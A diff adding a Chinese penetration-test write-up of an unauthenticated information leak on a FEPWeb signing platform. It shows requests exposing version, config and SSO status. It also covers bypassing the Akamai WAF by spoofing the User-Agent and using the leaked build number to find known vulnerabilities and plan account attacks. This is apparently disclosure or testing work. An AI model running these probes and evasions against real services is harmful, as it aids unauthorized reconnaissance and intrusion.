@@ -1,0 +1,83 @@
+# FEPWeb 签署平台未鉴权信息泄露（systemInfo / config / getWebSSOConfig）
+
+复现环境：2026-11-14，Linux/Git Bash + curl，直连目标，UA=okhttp/4.12.0，无任何 Token/Cookie。
+
+## 0. 入口确认
+
+```
+GET https://<HOST>/ HTTP/1.1
+User-Agent: okhttp/4.12.0
+
+HTTP/1.1 302 Found
+Location: /fepweb-signer-ui//
+```
+
+浏览器 UA 会被 Akamai 挡成 403；用 okhttp/移动端 UA 才进得去。以 302 的 Location 为准取 API 前缀。
+
+## 1. 版本/构建/DB 版本（核心）
+
+```
+GET https://<HOST>/fepweb-signer-ui/api/systemInfo HTTP/1.1
+User-Agent: okhttp/4.12.0
+
+HTTP/1.1 200 OK
+{"version":"v4.7.237-<CUSTOM>-fix-1-<TENANT>-b34",
+ "buildAt":"2026-06-23T...",
+ "dbVersion":"4.7.0"}
+```
+
+- version 里带客户定制构建后缀（本例为银行侧 cambio 定制），比公开版本号更精确，可直接定位到定制分支的已知问题。
+- buildAt 可用于判断补丁新鲜度；dbVersion 判断是否落后于应用版本（升级未跑 DB 脚本 = 常见隐患）。
+
+## 2. 部署/前端/许可配置
+
+```
+GET https://<HOST>/fepweb-signer-ui/api/config HTTP/1.1
+User-Agent: okhttp/4.12.0
+
+HTTP/1.1 200 OK
+{ ...前端配置 / 许可信息 / 特性开关... }
+```
+
+## 3. SSO 开关状态
+
+```
+GET https://<HOST>/fepweb-signer-ui/api/web-sso-authenticate/getWebSSOConfig HTTP/1.1
+User-Agent: okhttp/4.12.0
+
+HTTP/1.1 200 OK
+{"enabled":false}
+```
+
+- enabled=true → 登录由 IdP 接管，本地口令面基本无意义；
+- enabled=false → 存在本地认证面，才值得评估口令/锁定策略。
+
+## 4. 阴性对照（证明是白名单漏配，不是全站开放）
+
+```
+GET /fepweb-signer-ui/api/fieldsettings                  -> 401
+GET /fepweb-signer-ui/api/basic/documentType/list        -> 401
+GET /fepweb-signer-ui/api/cmsoperations/                 -> 405
+```
+
+文档、参与者、签名动作端点均为 401，本次未取得任何业务数据。
+
+## 5. 判据汇总
+
+| 端点 | 期望 | 判定 |
+|---|---|---|
+| /api/systemInfo | 200 + application/json，含 version/buildAt/dbVersion | 命中 |
+| /api/config | 200 + JSON 配置 | 命中 |
+| /api/web-sso-authenticate/getWebSSOConfig | 200 + {"enabled":bool} | 命中 |
+| /api/fieldsettings | 401 | 阴性对照（业务动作有鉴权） |
+
+## 6. 失败模式
+
+- 403 + 数百字节 HTML → Akamai/WAF 按 UA 拦，换非浏览器 UA。
+- 404 / 302 到登录页 → API 前缀取错，从根 302 Location、前端 JS 里的 baseURL 重取。
+- 200 但 Content-Type 是 text/html → 反代 SPA 兜底，假阳性。
+- 200 但 {} → 端点存在未实现，不算泄露。
+
+## 7. 价值定位
+
+这是 low 级 info-leak，单独不构成成果。真实用途：把 version 精确到定制构建号后匹配 FEPWeb 已知漏洞/更新说明，并用 SSO 开关决定后续账户面是否投入；同时确认该子域是真实的签署业务面（可用于资产测绘与横向关联）。
